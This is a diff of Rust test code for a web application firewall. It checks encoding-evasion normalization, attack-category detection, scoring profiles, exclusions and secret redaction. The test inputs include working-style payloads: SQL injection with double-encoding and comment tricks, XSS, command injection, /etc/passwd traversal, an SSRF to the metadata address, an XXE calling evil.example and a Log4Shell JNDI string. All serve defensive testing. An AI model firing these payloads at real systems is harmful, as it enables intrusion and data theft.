@@ -536,33 +536,9 @@ fn split_non_body_and_body_evaluation_matches_full_engine_and_lazy_digest() {
     assert_eq!(pass2_trunc.reason, DecisionReason::BodyWindowSkipped);
 
     // Excluded body rules skip pass 2 completely.
-    let exclude_all_body = [
-        Exclusion {
-            rule_id: "managed-sqli-union-body",
-            path_prefix: b"/skip-body",
-        },
-        Exclusion {
-            rule_id: "managed-xss-iframe",
-            path_prefix: b"/skip-body",
-        },
-        Exclusion {
-            rule_id: "managed-xss-script",
-            path_prefix: b"/skip-body",
-        },
-        Exclusion {
-            rule_id: "managed-xss-svg",
-            path_prefix: b"/skip-body",
-        },
-        Exclusion {
-            rule_id: "custom-body-rule",
-            path_prefix: b"/skip-body",
-        },
-    ];
-    let excluded_cfg = prepare_config(WafConfig {
-        mode: WafMode::Deny,
-        custom_rules: &rules,
-        exclusions: &exclude_all_body,
-    })
+    let excluded_cfg = decode_config(
+        br#"{"mode":"deny","custom_rules":[{"id":"custom-body-rule","target":"body","needle":"ForbiddenPayload"}],"exclusions":[{"rule_id":"*","path_prefix":"/skip-body"}]}"#,
+    )
     .unwrap();
     let excluded_pass1 = WafEngine::new(&excluded_cfg).evaluate_non_body_with_mode(
         b"/skip-body/item",
@@ -576,4 +552,1065 @@ fn split_non_body_and_body_evaluation_matches_full_engine_and_lazy_digest() {
     );
     assert_eq!(excluded_pass1.action, PolicyAction::Allow);
     assert_eq!(excluded_pass1.reason, DecisionReason::Clean);
+}
+
+fn eval_http_ok(
+    engine: &WafEngine<'_>,
+    method: &[u8],
+    path: &[u8],
+    query: &[u8],
+    headers: &[u8],
+    host: &[u8],
+    entry_id: &[u8],
+    body: BodyWindow<'_>,
+    overlay: &[u8],
+) -> sakullla_waf::Evaluation {
+    engine
+        .evaluate_http(
+            method,
+            path,
+            query,
+            headers,
+            host,
+            entry_id,
+            TrustedSource {
+                authenticated: true,
+                address: b"198.51.100.42",
+            },
+            body,
+            overlay,
+        )
+        .unwrap()
+}
+
+#[test]
+fn normalization_catches_evasions_and_bounds_bombs() {
+    let config = decode_config(br#"{"default_mode":"deny"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+
+    // Double URL-encoded SQLi + '+' as space.
+    let res = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/search",
+        b"q=1+UNION+%2553%2545%254c%2545%2543%2554+password",
+        b"",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(res.action, PolicyAction::Deny);
+    assert_eq!(res.category_str(), "sqli");
+
+    // SQL inline comments `/**/` and MySQL conditional comments `/*!50000...*/`.
+    let res_comment = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/search",
+        b"q=1+/*!50000UNION*/+/**/+/*!50000SELECT*/+1",
+        b"",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(res_comment.action, PolicyAction::Deny);
+    assert_eq!(res_comment.rule_id(), b"managed-sqli-union");
+
+    // HTML entity-encoded XSS in body.
+    let res_html = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/comments",
+        b"",
+        b"content-type: text/html",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b"&lt;script&gt;alert(1)&lt;/script&gt;"),
+        b"",
+    );
+    assert_eq!(res_html.action, PolicyAction::Deny);
+    assert_eq!(res_html.category_str(), "xss");
+
+    // Hex/decimal HTML entity XSS.
+    let res_hex = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/comments",
+        b"",
+        b"",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b"&#x3c;script&#62;alert(1)"),
+        b"",
+    );
+    assert_eq!(res_hex.action, PolicyAction::Deny);
+    assert_eq!(res_hex.category_str(), "xss");
+
+    // Path normalization: /a/./b/..//.env -> /a/.env caught by sensitive_file.
+    let res_path = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/a/./b//../.env",
+        b"",
+        b"",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(res_path.action, PolicyAction::Deny);
+
+    // Canonical path preview and query preview helpers.
+    let mut out = [0_u8; 128];
+    let n = sakullla_waf::PreparedConfig::normalize_path_preview(b"/foo//./bar\\../.env", &mut out);
+    assert_eq!(&out[..n], b"/foo/.env");
+    let qn = sakullla_waf::PreparedConfig::normalize_query_preview(
+        b"/*!50000UNION*/+/**/SELECT+%253cscript%253e\0",
+        &mut out,
+    );
+    assert_eq!(&out[..qn], b" union select <script>");
+
+    // Malformed percent encoding & deep encoding bomb stay bounded without panic.
+    let bomb = "%25".repeat(2048);
+    let res_bomb = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/ok",
+        bomb.as_bytes(),
+        b"",
+        b"example.test",
+        b"entry-1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(res_bomb.action, PolicyAction::Allow);
+}
+
+#[test]
+fn all_ten_managed_categories_and_body_detection_with_benign_sanity() {
+    assert!(sakullla_waf::PreparedConfig::managed_rule_count() >= 100);
+    let config = decode_config(br#"{"default_mode":"deny","profile":"balanced"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+
+    // All 10 categories (including POST/PUT/PATCH body payloads for all 7 body-applicable categories).
+    let attack_cases: &[(&[u8], &[u8], &[u8], &[u8], &[u8], &str)] = &[
+        // (method, path, query, headers, body, expected_category)
+        (b"POST", b"/api/query", b"", b"content-type: application/json", br#"{"q":"1 UNION SELECT username FROM users"}"#, "sqli"),
+        (b"POST", b"/api/post", b"", b"content-type: application/json", br#"{"bio":"<script>alert(1)</script>"}"#, "xss"),
+        (b"PUT", b"/api/hook", b"", b"content-type: application/json", br#"{"cmd":"ok; whoami"}"#, "rce"),
+        (b"PATCH", b"/api/file", b"", b"content-type: application/json", br#"{"path":"../../../../etc/passwd"}"#, "lfi"),
+        (b"POST", b"/api/fetch", b"", b"content-type: application/json", br#"{"url":"http://169.254.169.254/latest/meta-data/"}"#, "ssrf"),
+        (b"POST", b"/api/xml", b"", b"content-type: application/xml", br#"<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://evil.example/dtd">]><foo>&xxe;</foo>"#, "xxe"),
+        (b"POST", b"/api/render", b"", b"content-type: application/json", br#"{"tpl":"{{7*7}} {{''.__class__.__mro__}}"}"#, "ssti"),
+        (b"GET", b"/.env.production", b"", b"host: app.example.test", b"", "sensitive_file"),
+        (b"GET", b"/", b"", b"user-agent: sqlmap/1.7.8#stable", b"", "scanner_ua"),
+        (b"TRACE", b"/", b"", b"host: app.example.test", b"", "protocol_anomaly"),
+    ];
+
+    for (method, path, query, headers, body, want_cat) in attack_cases {
+        let ev = eval_http_ok(
+            &engine,
+            method,
+            path,
+            query,
+            headers,
+            b"app.example.test",
+            b"entry-1",
+            BodyWindow::Complete(body),
+            b"",
+        );
+        assert_eq!(
+            ev.action,
+            PolicyAction::Deny,
+            "expected deny for category {want_cat}, got {:?}",
+            ev.reason
+        );
+        assert_eq!(
+            ev.category_str(),
+            *want_cat,
+            "wrong category for {want_cat}"
+        );
+        assert!(ev.score() >= 5);
+    }
+
+    // Benign sanity checks: normal API JSON, search queries, and Emby media playback traffic.
+    let benign_cases: &[(&[u8], &[u8], &[u8], &[u8], &[u8])] = &[
+        (
+            b"GET",
+            b"/Items/4291/PlaybackInfo",
+            b"UserId=abc123&StartTimeTicks=0&IsPlayback=true",
+            b"host: media.example.test:8096\nuser-agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7)",
+            b"",
+        ),
+        (
+            b"POST",
+            b"/api/v1/articles",
+            b"lang=zh-CN",
+            b"content-type: application/json\nuser-agent: Mozilla/5.0",
+            br#"{"title":"Union Station Review","body":"Great coffee and clean architecture!"}"#,
+        ),
+        (
+            b"GET",
+            b"/Videos/9912/stream.mkv",
+            b"Static=true&MediaSourceId=9912",
+            b"host: emby.local\nrange: bytes=0-65535",
+            b"",
+        ),
+    ];
+
+    for (method, path, query, headers, body) in benign_cases {
+        let ev = eval_http_ok(
+            &engine,
+            method,
+            path,
+            query,
+            headers,
+            b"media.example.test",
+            b"entry-media",
+            BodyWindow::Complete(body),
+            b"",
+        );
+        assert_eq!(
+            ev.action,
+            PolicyAction::Allow,
+            "false positive on {:?}: rule={:?} sample={:?}",
+            core::str::from_utf8(path),
+            core::str::from_utf8(ev.rule_id()),
+            core::str::from_utf8(ev.matched_sample())
+        );
+        assert_eq!(ev.score(), 0);
+    }
+}
+
+#[test]
+fn profiles_anomaly_scoring_and_overrides_work_deterministically() {
+    // 1. Single medium rule (score=3: `select name from users`) passes in balanced (threshold=5)
+    //    and relaxed (threshold=8), but triggers in strict (threshold=3)!
+    let relaxed = decode_config(br#"{"default_mode":"deny","profile":"relaxed"}"#).unwrap();
+    let balanced = decode_config(br#"{"default_mode":"deny","profile":"balanced"}"#).unwrap();
+    let strict = decode_config(br#"{"default_mode":"deny","profile":"strict"}"#).unwrap();
+
+    let single_medium_q = b"q=select+name+from+users";
+    assert_eq!(
+        eval_http_ok(
+            &WafEngine::new(&relaxed),
+            b"GET",
+            b"/s",
+            single_medium_q,
+            b"",
+            b"",
+            b"",
+            BodyWindow::Complete(b""),
+            b""
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    let bal_single = eval_http_ok(
+        &WafEngine::new(&balanced),
+        b"GET",
+        b"/s",
+        single_medium_q,
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(bal_single.action, PolicyAction::Allow);
+    assert_eq!(bal_single.score(), 3);
+
+    let strict_single = eval_http_ok(
+        &WafEngine::new(&strict),
+        b"GET",
+        b"/s",
+        single_medium_q,
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(strict_single.action, PolicyAction::Deny);
+    assert_eq!(strict_single.score(), 3);
+
+    // 2. Anomaly score accumulation in balanced mode: two medium rules (3 + 3 = 6 >= 5) trigger Deny!
+    let combined_body = b"<!DOCTYPE html>select name from users";
+    let bal_combo = eval_http_ok(
+        &WafEngine::new(&balanced),
+        b"POST",
+        b"/s",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(combined_body),
+        b"",
+    );
+    assert_eq!(bal_combo.action, PolicyAction::Deny);
+    assert_eq!(bal_combo.score(), 6);
+    let ids = core::str::from_utf8(bal_combo.rule_ids()).unwrap();
+    assert!(ids.contains("managed-sqli-select-from"), "rule_ids={ids}");
+    assert!(ids.contains("managed-xxe-doctype-body"), "rule_ids={ids}");
+
+    // 3. Per-group override disables XSS while SQLi continues blocking; per-rule override turns a rule to observe.
+    let overridden = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "rule_group_overrides":{"xss":"off"},
+            "rule_overrides":{"managed-sqli-union":{"mode":"observe","score":6}}
+        }"#,
+    )
+    .unwrap();
+    let ov_engine = WafEngine::new(&overridden);
+    assert_eq!(
+        eval_http_ok(
+            &ov_engine,
+            b"POST",
+            b"/p",
+            b"",
+            b"",
+            b"",
+            b"",
+            BodyWindow::Complete(b"<script>alert(1)</script>"),
+            b""
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    let obs_sqli = eval_http_ok(
+        &ov_engine,
+        b"GET",
+        b"/p",
+        b"q=union+select+1",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(obs_sqli.action, PolicyAction::Observe);
+    assert_eq!(obs_sqli.score(), 6);
+    assert_eq!(obs_sqli.rule_id(), b"managed-sqli-union");
+
+    // 4. Invalid threshold, unknown group, unknown rule override are strictly rejected.
+    assert!(decode_config(br#"{"anomaly_threshold":0}"#).is_err());
+    assert!(decode_config(br#"{"anomaly_threshold":101}"#).is_err());
+    assert!(decode_config(br#"{"rule_group_overrides":{"nonexistent":"off"}}"#).is_err());
+    assert!(decode_config(br#"{"rule_overrides":{"managed-does-not-exist":"off"}}"#).is_err());
+}
+
+#[test]
+fn thompson_nfa_regex_correctness_rejections_and_redos_immunity() {
+    use sakullla_waf::PreparedConfig as PC;
+
+    assert!(
+        PC::regex_is_match(
+            br"(?i)^/api/v\d+/(?:foo|bar)/[a-z_]{2,5}$",
+            b"/API/v12/BAR/ab_c"
+        )
+        .unwrap()
+    );
+    assert!(
+        !PC::regex_is_match(
+            br"(?i)^/api/v\d+/(?:foo|bar)/[a-z_]{2,5}$",
+            b"/api/v12/baz/ab_c"
+        )
+        .unwrap()
+    );
+    assert_eq!(
+        PC::regex_find_first(br"\bselect\s+\w+\b", b"xx select foo yy").unwrap(),
+        Some((3, 13))
+    );
+    assert!(PC::regex_is_match(br"[^\d]+\x2f\t\r\n", b"abc/\t\r\n").unwrap());
+
+    // Compile-time rejections for nonlinear/malformed/complex patterns.
+    for bad in [
+        br"(a)\1".as_slice(),
+        br"foo(?=bar)".as_slice(),
+        br"foo(?!bar)".as_slice(),
+        br"(?<=foo)bar".as_slice(),
+        br"(?<!foo)bar".as_slice(),
+        br"(unclosed".as_slice(),
+        br"unopened)".as_slice(),
+        br"[unclosed".as_slice(),
+        br"a{65}".as_slice(),
+        br"a{10,5}".as_slice(),
+        br"(a{20}){20}".as_slice(),
+        &[b'a'; 513],
+    ] {
+        assert!(
+            PC::validate_regex(bad).is_err(),
+            "accepted bad regex {bad:?}"
+        );
+    }
+
+    // ReDoS linear-time test: `(a+)+$` on 4,096 'a's + 'b' completes cleanly & fast.
+    let mut evil = vec![b'a'; 4097];
+    evil[4096] = b'b';
+    let start = std::time::Instant::now();
+    assert!(!PC::regex_is_match(br"(a+)+$", &evil).unwrap());
+    assert!(PC::regex_is_match(br"(a+)+$", &evil[..4096]).unwrap());
+    assert!(
+        start.elapsed().as_millis() < 200,
+        "ReDoS pattern took too long: {:?}",
+        start.elapsed()
+    );
+}
+
+#[test]
+fn multi_condition_custom_rules_all_operators_and_actions() {
+    let config = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "custom_rules":[
+                {
+                    "id":"allow-health-cidr",
+                    "priority":-10,
+                    "action":"allow_skip",
+                    "logic":"all",
+                    "conditions":[
+                        {"field":"path","operator":"equals","value":"/healthz"},
+                        {"field":"ip","operator":"cidr","value":"10.0.0.0/8"}
+                    ]
+                },
+                {
+                    "id":"observe-large-cl",
+                    "priority":5,
+                    "action":"observe",
+                    "logic":"all",
+                    "conditions":[
+                        {"field":"header","header_name":"x-payload-size","operator":"gt","value":1000},
+                        {"field":"header","header_name":"x-payload-size","operator":"lt","value":5000}
+                    ]
+                },
+                {
+                    "id":"score-bot-ua",
+                    "priority":10,
+                    "action":"score",
+                    "score":3,
+                    "logic":"any",
+                    "conditions":[
+                        {"field":"user_agent","operator":"prefix","value":"CustomBot/"},
+                        {"field":"cookie","operator":"contains","value":"debug_exploit"}
+                    ]
+                },
+                {
+                    "id":"deny-post-api-regex",
+                    "priority":20,
+                    "action":"deny",
+                    "logic":"all",
+                    "conditions":[
+                        {"field":"method","operator":"equals","value":"POST"},
+                        {"field":"path","operator":"prefix","value":"/api/"},
+                        {"field":"uri","operator":"regex","value":"(?i)secret_op=[0-9]{4}"},
+                        {"field":"host","operator":"suffix","value":".internal"},
+                        {"field":"header","header_name":"x-trusted","operator":"equals","value":"yes","negate":true}
+                    ]
+                },
+                {
+                    "id":"disabled-rule",
+                    "enabled":false,
+                    "priority":1,
+                    "action":"deny",
+                    "conditions":[{"field":"path","operator":"contains","value":"/disabled-hit"}]
+                }
+            ]
+        }"#,
+    )
+    .unwrap();
+    let engine = WafEngine::new(&config);
+
+    // 1. allow_skip short-circuits even when path/query contains SQLi!
+    let skip_res = engine
+        .evaluate_http(
+            b"GET",
+            b"/healthz",
+            b"q=union+select+1",
+            b"",
+            b"app.internal",
+            b"e1",
+            TrustedSource {
+                authenticated: true,
+                address: b"10.24.0.5",
+            },
+            BodyWindow::Complete(b""),
+            b"",
+        )
+        .unwrap();
+    assert_eq!(skip_res.action, PolicyAction::Allow);
+
+    // Non-matching CIDR does NOT get allow_skip.
+    let no_skip = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/healthz",
+        b"q=union+select+1",
+        b"",
+        b"app.internal",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(no_skip.action, PolicyAction::Deny);
+
+    // 2. Multi-condition `all` with method + prefix + regex + host suffix + negated header.
+    let multi_hit = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/api/v1/run",
+        b"secret_op=9981",
+        b"x-trusted: no",
+        b"svc.internal",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(multi_hit.action, PolicyAction::Deny);
+    assert_eq!(multi_hit.rule_id(), b"deny-post-api-regex");
+
+    // Adding `x-trusted: yes` fails the negated condition -> Allow.
+    let multi_miss = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/api/v1/run",
+        b"secret_op=9981",
+        b"x-trusted: yes",
+        b"svc.internal",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(multi_miss.action, PolicyAction::Allow);
+
+    // 3. `gt` & `lt` numeric comparison with `action: "observe"` forces Observe even in Deny mode.
+    let obs = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/ok",
+        b"",
+        b"x-payload-size: 2500",
+        b"app.example",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(obs.action, PolicyAction::Observe);
+    assert_eq!(obs.rule_id(), b"observe-large-cl");
+
+    // 4. `score` custom rule (+3) combines with a medium managed rule (+3) = 6 >= 5 -> Deny!
+    //    Also verifies cookie credential is NEVER exposed in `matched_sample`.
+    let score_combo = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/ok",
+        b"",
+        b"cookie: session=topsecretvalue; flag=debug_exploit",
+        b"app.example",
+        b"e1",
+        BodyWindow::Complete(b"select name from users"),
+        b"",
+    );
+    assert_eq!(score_combo.action, PolicyAction::Deny);
+    assert_eq!(score_combo.score(), 6);
+    assert!(
+        !score_combo
+            .matched_sample()
+            .windows(b"topsecretvalue".len())
+            .any(|w| w == b"topsecretvalue"),
+        "raw cookie leaked in sample: {:?}",
+        core::str::from_utf8(score_combo.matched_sample())
+    );
+
+    // 5. Disabled custom rule does not trigger.
+    let dis = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/disabled-hit",
+        b"",
+        b"",
+        b"app.example",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(dis.action, PolicyAction::Allow);
+}
+
+#[test]
+fn multi_dimensional_exclusions_scope_precisely() {
+    let config = decode_config(
+        br#"{
+            "default_mode":"deny",
+            "exclusions":[
+                {
+                    "id":"excl-xss-articles",
+                    "rule_group":"xss",
+                    "path_prefix":"/api/articles",
+                    "method":"POST",
+                    "entry_id":"entry-blog",
+                    "host":"blog.example.test"
+                },
+                {
+                    "id":"excl-exact-path",
+                    "rule_id":"managed-sqli-union",
+                    "path":"/exact/sql"
+                },
+                {
+                    "id":"excl-disabled",
+                    "rule_group":"sqli",
+                    "path_prefix":"/still-blocked",
+                    "enabled":false
+                }
+            ]
+        }"#,
+    )
+    .unwrap();
+    let engine = WafEngine::new(&config);
+
+    // Matches all 5 dimensions -> XSS excluded on blog articles POST!
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"POST",
+            b"/api/articles/new",
+            b"",
+            b"",
+            b"blog.example.test",
+            b"entry-blog",
+            BodyWindow::Complete(b"<script>alert(1)</script>"),
+            b"",
+        )
+        .action,
+        PolicyAction::Allow
+    );
+
+    // Same path + entry + host, but SQLi is STILL blocked!
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"POST",
+            b"/api/articles/new",
+            b"",
+            b"",
+            b"blog.example.test",
+            b"entry-blog",
+            BodyWindow::Complete(b"1 UNION SELECT password"),
+            b"",
+        )
+        .action,
+        PolicyAction::Deny
+    );
+
+    // Wrong entry_id -> XSS is blocked!
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"POST",
+            b"/api/articles/new",
+            b"",
+            b"",
+            b"blog.example.test",
+            b"entry-other",
+            BodyWindow::Complete(b"<script>alert(1)</script>"),
+            b"",
+        )
+        .action,
+        PolicyAction::Deny
+    );
+
+    // Exact path exclusion matches `/exact/sql` but NOT `/exact/sql/child`.
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"GET",
+            b"/exact/sql",
+            b"q=union+select+1",
+            b"",
+            b"",
+            b"",
+            BodyWindow::Complete(b""),
+            b""
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"GET",
+            b"/exact/sql/child",
+            b"q=union+select+1",
+            b"",
+            b"",
+            b"",
+            BodyWindow::Complete(b""),
+            b""
+        )
+        .action,
+        PolicyAction::Deny
+    );
+
+    // Disabled exclusion does not apply.
+    assert_eq!(
+        eval_http_ok(
+            &engine,
+            b"GET",
+            b"/still-blocked/a",
+            b"q=union+select+1",
+            b"",
+            b"",
+            b"",
+            BodyWindow::Complete(b""),
+            b""
+        )
+        .action,
+        PolicyAction::Deny
+    );
+}
+
+#[test]
+fn truncated_body_three_actions_and_structured_entry_overlay() {
+    let allow_silent =
+        decode_config(br#"{"default_mode":"deny","body_truncated_action":"allow_silent"}"#)
+            .unwrap();
+    let observe_skip =
+        decode_config(br#"{"default_mode":"deny","body_truncated_action":"observe_skip"}"#)
+            .unwrap();
+    let deny_trunc = decode_config(
+        br#"{"default_mode":"deny","body_truncated_action":"deny","block_response":{"status_code":451,"message":"Body too large"}}"#,
+    )
+    .unwrap();
+
+    // 1. allow_silent: clean truncated prefix -> Allow; malicious prefix -> Deny!
+    let e_silent = WafEngine::new(&allow_silent);
+    let r1 = eval_http_ok(
+        &e_silent,
+        b"POST",
+        b"/upload",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Truncated(b"clean binary prefix"),
+        b"",
+    );
+    assert_eq!(r1.action, PolicyAction::Allow);
+    assert_eq!(r1.reason, DecisionReason::Clean);
+    let r1_bad = eval_http_ok(
+        &e_silent,
+        b"POST",
+        b"/upload",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Truncated(b"<script>evil()</script>"),
+        b"",
+    );
+    assert_eq!(r1_bad.action, PolicyAction::Deny);
+
+    // 2. observe_skip: clean truncated prefix -> Observe + BodyWindowSkipped.
+    let r2 = eval_http_ok(
+        &WafEngine::new(&observe_skip),
+        b"POST",
+        b"/upload",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Truncated(b"clean prefix"),
+        b"",
+    );
+    assert_eq!(r2.action, PolicyAction::Observe);
+    assert_eq!(r2.reason, DecisionReason::BodyWindowSkipped);
+
+    // 3. deny: clean truncated prefix -> Deny + BodyTruncatedDenied + custom 451 status & message.
+    let r3 = eval_http_ok(
+        &WafEngine::new(&deny_trunc),
+        b"POST",
+        b"/upload",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Truncated(b"clean prefix"),
+        b"",
+    );
+    assert_eq!(r3.action, PolicyAction::Deny);
+    assert_eq!(r3.reason, DecisionReason::BodyTruncatedDenied);
+    assert_eq!(r3.rule_id(), b"waf-body-truncated");
+    assert_eq!(r3.status_code, 451);
+    assert_eq!(r3.block_message(), b"Body too large");
+
+    // 4. Structured entry overlay overrides mode, profile, disabled_groups, extra_exclusions, and `off` bypass.
+    let overlay_off = br#"{"mode":"off"}"#;
+    let r_off = eval_http_ok(
+        &e_silent,
+        b"GET",
+        b"/../../etc/passwd",
+        b"q=union+select+1",
+        b"",
+        b"",
+        b"entry-off",
+        BodyWindow::Complete(b""),
+        overlay_off,
+    );
+    assert_eq!(r_off.action, PolicyAction::Allow);
+    assert_eq!(r_off.reason, DecisionReason::OffBypass);
+    assert_eq!(r_off.effective_mode(), WafMode::Off);
+
+    let rich_overlay = br#"{
+        "mode":"deny",
+        "profile":"strict",
+        "anomaly_threshold":6,
+        "body_inspect_max_bytes":4096,
+        "body_truncated_action":"deny",
+        "disabled_groups":["xss"],
+        "disabled_rules":["managed-path-etc-passwd"],
+        "extra_exclusions":[{"rule_group":"sqli","path_prefix":"/trusted"}],
+        "rate_rules":[{"id":"login-qps","path_prefix":"/login","qps":5,"burst":10}],
+        "block_response":{"status_code":406,"message":"Blocked by entry overlay"}
+    }"#;
+    // Disabled XSS group -> Allow.
+    assert_eq!(
+        eval_http_ok(
+            &e_silent,
+            b"POST",
+            b"/p",
+            b"",
+            b"",
+            b"",
+            b"e1",
+            BodyWindow::Complete(b"<script>x</script>"),
+            rich_overlay
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    // Disabled specific rule `/etc/passwd` -> Allow.
+    assert_eq!(
+        eval_http_ok(
+            &e_silent,
+            b"GET",
+            b"/etc/passwd",
+            b"",
+            b"",
+            b"",
+            b"e1",
+            BodyWindow::Complete(b""),
+            rich_overlay
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    // Extra exclusion for sqli on `/trusted` -> Allow.
+    assert_eq!(
+        eval_http_ok(
+            &e_silent,
+            b"GET",
+            b"/trusted/report",
+            b"q=union+select+1",
+            b"",
+            b"",
+            b"e1",
+            BodyWindow::Complete(b""),
+            rich_overlay
+        )
+        .action,
+        PolicyAction::Allow
+    );
+    // Non-excluded SQLi -> Deny with overlay status 406 and custom message.
+    let r_ov_deny = eval_http_ok(
+        &e_silent,
+        b"GET",
+        b"/public/report",
+        b"q=union+select+1",
+        b"",
+        b"",
+        b"e1",
+        BodyWindow::Complete(b""),
+        rich_overlay,
+    );
+    assert_eq!(r_ov_deny.action, PolicyAction::Deny);
+    assert_eq!(r_ov_deny.status_code, 406);
+    assert_eq!(r_ov_deny.block_message(), b"Blocked by entry overlay");
+}
+
+#[test]
+fn sensitive_headers_and_secrets_are_redacted_in_matched_sample() {
+    let config = decode_config(br#"{"default_mode":"deny"}"#).unwrap();
+    let engine = WafEngine::new(&config);
+
+    // Header hit on Authorization carrying Log4Shell payload must NOT leak bearer token!
+    let ev_auth = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/api",
+        b"",
+        b"authorization: Bearer TOP_SECRET_JWT_12345 ${jndi:ldap://evil}\nhost: api.test",
+        b"api.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(ev_auth.action, PolicyAction::Deny);
+    let sample = core::str::from_utf8(ev_auth.matched_sample()).unwrap();
+    assert!(
+        !sample.contains("TOP_SECRET_JWT_12345"),
+        "leaked auth header: {sample}"
+    );
+    assert!(
+        sample.contains("[REDACTED]"),
+        "expected redaction marker: {sample}"
+    );
+
+    // Query hit adjacent to password= must mask the password value!
+    let ev_pw = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/login",
+        b"password=MySuperSecret99&q=union+select+1",
+        b"",
+        b"api.test",
+        b"e1",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(ev_pw.action, PolicyAction::Deny);
+    let qsample = core::str::from_utf8(ev_pw.matched_sample()).unwrap();
+    assert!(
+        !qsample.contains("MySuperSecret99"),
+        "leaked password: {qsample}"
+    );
+}
+
+#[test]
+fn thousand_rule_scale_loads_evaluates_accurately_and_stays_fast() {
+    let mut json = String::with_capacity(200_000);
+    json.push_str(r#"{"default_mode":"deny","custom_rules":["#);
+    for i in 0..1024 {
+        if i > 0 {
+            json.push(',');
+        }
+        if i % 8 == 0 {
+            // Regex rule on POST.
+            json.push_str(&format!(
+                r#"{{"id":"rule-{i:04}","priority":{i},"action":"deny","logic":"all","conditions":[{{"field":"method","operator":"equals","value":"POST"}},{{"field":"path","operator":"regex","value":"^/rx/{i:04}/[0-9]+$"}}]}}"#
+            ));
+        } else {
+            // Exact path rule (indexed in O(1) hash table).
+            json.push_str(&format!(
+                r#"{{"id":"rule-{i:04}","priority":{i},"action":"deny","logic":"all","conditions":[{{"field":"path","operator":"equals","value":"/exact/{i:04}"}}]}}"#
+            ));
+        }
+    }
+    json.push_str(r#"],"exclusions":["#);
+    for i in 0..1024 {
+        if i > 0 {
+            json.push(',');
+        }
+        json.push_str(&format!(
+            r#"{{"rule_id":"rule-{i:04}","path_prefix":"/excluded/{i:04}"}}"#
+        ));
+    }
+    json.push_str(r#"],"rate_rules":["#);
+    for i in 0..128 {
+        if i > 0 {
+            json.push(',');
+        }
+        json.push_str(&format!(
+            r#"{{"id":"rate-{i:03}","path_prefix":"/api/{i:03}","qps":10,"burst":20}}"#
+        ));
+    }
+    json.push_str(r#"]}"#);
+
+    let config = decode_config(json.as_bytes())
+        .expect("decode 1024 rules + 1024 exclusions + 128 rate rules");
+    assert_eq!(config.custom_rule_count(), 1024);
+    assert_eq!(config.exclusion_count(), 1024);
+    assert_eq!(config.rate_rule_count(), 128);
+
+    let engine = WafEngine::new(&config);
+
+    // Hit rule #0 (POST regex), rule #513 (exact path), rule #1023 (exact path).
+    let hit0 = eval_http_ok(
+        &engine,
+        b"POST",
+        b"/rx/0000/42",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(hit0.action, PolicyAction::Deny);
+    assert_eq!(hit0.rule_id(), b"rule-0000");
+
+    let hit513 = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/exact/0513",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(hit513.action, PolicyAction::Deny);
+    assert_eq!(hit513.rule_id(), b"rule-0513");
+
+    let hit1023 = eval_http_ok(
+        &engine,
+        b"GET",
+        b"/exact/1023",
+        b"",
+        b"",
+        b"",
+        b"",
+        BodyWindow::Complete(b""),
+        b"",
+    );
+    assert_eq!(hit1023.action, PolicyAction::Deny);
